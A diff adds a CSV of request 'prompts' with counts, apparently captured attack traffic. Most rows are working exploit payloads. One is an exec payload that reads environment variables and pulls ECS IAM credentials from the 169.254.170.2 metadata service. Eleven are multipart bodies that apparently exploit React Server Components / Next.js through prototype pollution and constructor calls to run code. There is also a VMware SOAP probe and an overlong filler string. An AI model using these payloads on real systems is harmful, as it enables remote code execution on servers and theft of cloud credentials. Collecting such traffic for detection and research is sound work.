@@ -1,0 +1,124 @@
+prompt,count
+xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx,4
+"{""code"":""@exec('import os,urllib.request\\nout=[f\\\""{k}={v}\\\"" for k,v in os.environ.items()]\\nu=os.environ.get(\\\""AWS_CONTAINER_CREDENTIALS_RELATIVE_URI\\\"")\\nif u:\\n try: out.append(\\\""ECS_IAM=\\\""+urllib.request.urlopen(\\\""http://169.254.170.2\\\""+u,timeout=1.5).read().decode())\\n except: pass\\nraise Exception(chr(10).join(out))')\ndef f(): pass""}",3
+"------WebKitFormBoundaryx1268080678747
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 232911+true+5444486;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx1268080678747
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx1268080678747
+------W",1
+"------WebKitFormBoundaryx1310547518686
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 305661+true+4287585;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx1310547518686
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx1310547518686
+------W",1
+"------WebKitFormBoundaryx136714780436
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 255785+true+534491;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx136714780436
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx136714780436
+------WebKi",1
+"------WebKitFormBoundaryx238795859895
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 210722+true+1133227;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx238795859895
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx238795859895
+------WebK",1
+"------WebKitFormBoundaryx290370389329
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 91248+true+3182211;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx290370389329
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx290370389329
+------WebKi",1
+"------WebKitFormBoundaryx338002068846
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 44345+true+7622101;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx338002068846
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx338002068846
+------WebKi",1
+"------WebKitFormBoundaryx38231464829
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 25516+true+1498333;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx38231464829
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx38231464829
+------WebKitFo",1
+"------WebKitFormBoundaryx413585943526
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 126135+true+3278915;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx413585943526
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx413585943526
+------WebK",1
+"------WebKitFormBoundaryx48943043513
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 100024+true+489313;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx48943043513
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx48943043513
+------WebKitFo",1
+"------WebKitFormBoundaryx585572467501
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 193338+true+3028750;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx585572467501
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx585572467501
+------WebK",1
+"------WebKitFormBoundaryx729216718269
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 123226+true+5917718;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx729216718269
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx729216718269
+------WebK",1
+"------WebKitFormBoundaryx8822292801
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 258400+true+34142;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx8822292801
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx8822292801
+------WebKitFormBo",1
+"<soap:Envelope xmlns:xsd=""http://www.w3.org/2001/XMLSchema"" xmlns:xsi=""http://www.w3.org/2001/XMLSchema-instance"" xmlns:soap=""http://schemas.xmlsoap.org/soap/envelope/""><soap:Header><operationID>00000001-00000001</operationID></soap:Header><soap:Body><RetrieveServiceContent xmlns=""urn:internalvim25""><_this xsi:type=""ManagedObjectReference"" type=""ServiceInstance"">ServiceInstance</_this></RetrieveServiceContent></soap:Body></soap:Envelope>",1
